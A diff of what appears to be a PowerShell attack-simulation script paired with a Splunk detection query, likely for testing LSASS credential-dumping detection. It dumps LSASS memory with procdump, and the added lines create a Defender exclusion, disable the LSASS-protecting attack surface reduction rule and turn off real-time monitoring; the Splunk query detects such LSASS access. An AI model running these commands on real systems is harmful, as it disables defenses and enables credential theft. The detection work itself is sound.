@@ -12,6 +12,14 @@ Expand-Archive -Path "$dir\Procdump.zip" -DestinationPath $dir -Force
 
 & "C:\Temp\Sysinternals\procdump.exe" -accepteula -ma lsass.exe C:\Temp\lsass_benign.dmp
 
+Get-MpComputerStatus | Select-Object RealTimeProtectionEnabled, IsTamperProtected
+Test-Path "C:\Temp\Sysinternals\procdump.exe"
+
+Unblock-File "C:\Temp\Sysinternals\procdump.exe"
+Add-MpPreference -ExclusionPath "C:\Temp"
+Set-MpPreference -AttackSurfaceReductionRules_Ids 9e6c4e1f-7d60-472f-ba1a-a39ef669e4b2 -AttackSurfaceReductionRules_Actions Disabled
+Set-MpPreference -DisableRealtimeMonitoring $true
+
 index=main host="winendpoint" source="WinEventLog:Microsoft-Windows-Sysmon/Operational"
 EventCode=10 TargetImage="*\\lsass.exe"
 (GrantedAccess="0x1010" OR GrantedAccess="0x1410" OR GrantedAccess="0x1438" OR GrantedAccess="0x143a" OR GrantedAccess="0x1fffff" OR GrantedAccess="0x1f1fff" OR GrantedAccess="0x1f3fff")
